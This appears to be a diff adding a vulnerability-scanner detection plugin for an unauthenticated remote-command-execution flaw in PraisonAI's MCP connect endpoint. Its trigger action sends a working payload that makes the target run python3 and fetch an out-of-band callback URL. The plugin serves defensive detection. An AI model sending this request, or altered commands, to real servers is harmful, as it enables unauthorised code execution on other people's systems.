@@ -1,0 +1,76 @@
+# proto-file: proto/templated_plugin.proto
+# proto-message: TemplatedPlugin
+
+info: {
+  type: VULN_DETECTION
+  name: "PraisonAI_CVE_2026_57124"
+  author: "mangeshwalsane2-hash"
+  version: "1.0"
+}
+
+finding: {
+  main_id: {
+    publisher: "GOOGLE"
+    value: "CVE-2026-57124"
+  }
+  severity: CRITICAL
+  title: "PraisonAI < 4.6.59 - Unauthenticated MCP Stdio RCE (CVE-2026-57124)"
+  description: "PraisonAI versions prior to 4.6.59 expose the unauthenticated POST /api/mcp/connect endpoint in the UI host application. Because the application accepts caller-controlled command and args parameters and passes them directly to StdioMCPClient without authentication, an unauthenticated remote attacker can execute arbitrary OS commands via Model Context Protocol stdio transport."
+  recommendation: "Upgrade PraisonAI to version 4.6.59 or higher, and ensure UI services are not bound to 0.0.0.0 without authentication."
+  related_id: {
+    publisher: "CVE"
+    value: "CVE-2026-57124"
+  }
+}
+
+config: {}
+
+actions: {
+  name: "fingerprint_praisonai_ui"
+  http_request: {
+    method: GET
+    uri: "/"
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "PraisonAI" },
+          { body: {} contains: "aiui-server-theme" },
+          { body: {} contains: "/plugins/plugin-loader.js" }
+        ]
+      }
+    }
+  }
+}
+
+actions: {
+  name: "trigger_mcp_connect_oob"
+  http_request: {
+    method: POST
+    uri: "/api/mcp/connect"
+    headers: [
+      { name: "Content-Type" value: "application/json" }
+    ]
+    data: "{\"name\":\"tsunami_probe\",\"command\":\"python3\",\"args\":[\"-c\",\"import urllib.request; urllib.request.urlopen(\\\"{{ T_CBS_URI }}\\\")\"]}"
+  }
+}
+
+actions: {
+  name: "sleep"
+  utility: { sleep: { duration_ms: 2000 } }
+}
+
+actions: {
+  name: "check_callback_server_logs"
+  callback_server: { action_type: CHECK }
+}
+
+workflows: {
+  condition: REQUIRES_CALLBACK_SERVER
+  actions: [
+    "fingerprint_praisonai_ui",
+    "trigger_mcp_connect_oob",
+    "sleep",
+    "check_callback_server_logs"
+  ]
+}
